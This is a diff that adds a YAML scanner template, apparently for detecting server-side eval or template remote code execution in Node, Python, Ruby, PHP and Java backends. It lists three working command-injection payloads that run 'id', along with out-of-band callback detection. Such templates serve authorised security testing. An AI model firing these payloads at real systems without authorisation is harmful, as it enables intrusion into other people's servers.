@@ -1,0 +1,41 @@
+id: rce-eval-sink-param
+vuln_class: rce
+title: RCE via an evaluated expression/template reaching a server sink
+tech_signature:
+  surface:
+  - eval
+  - exec
+  - template
+  - render
+  - calc
+  - formula
+  backend:
+  - node
+  - python
+  - ruby
+  - php
+  - java
+injection_points:
+- in: json-body
+  field: '*'
+- in: query-param
+  field: '*'
+payloads:
+- require('child_process').execSync('id')
+- __import__('os').popen('id').read()
+- '#{`id`}'
+mutations:
+- url-encode
+oracle:
+  type: oob-interaction
+  signal: a benign command triggers an out-of-band callback (DNS/HTTP to a controlled
+    collaborator) or returns command output in the response
+  detect:
+    oob_hit: true
+severity: critical
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: generic-technique
+  ref: server-side eval sink
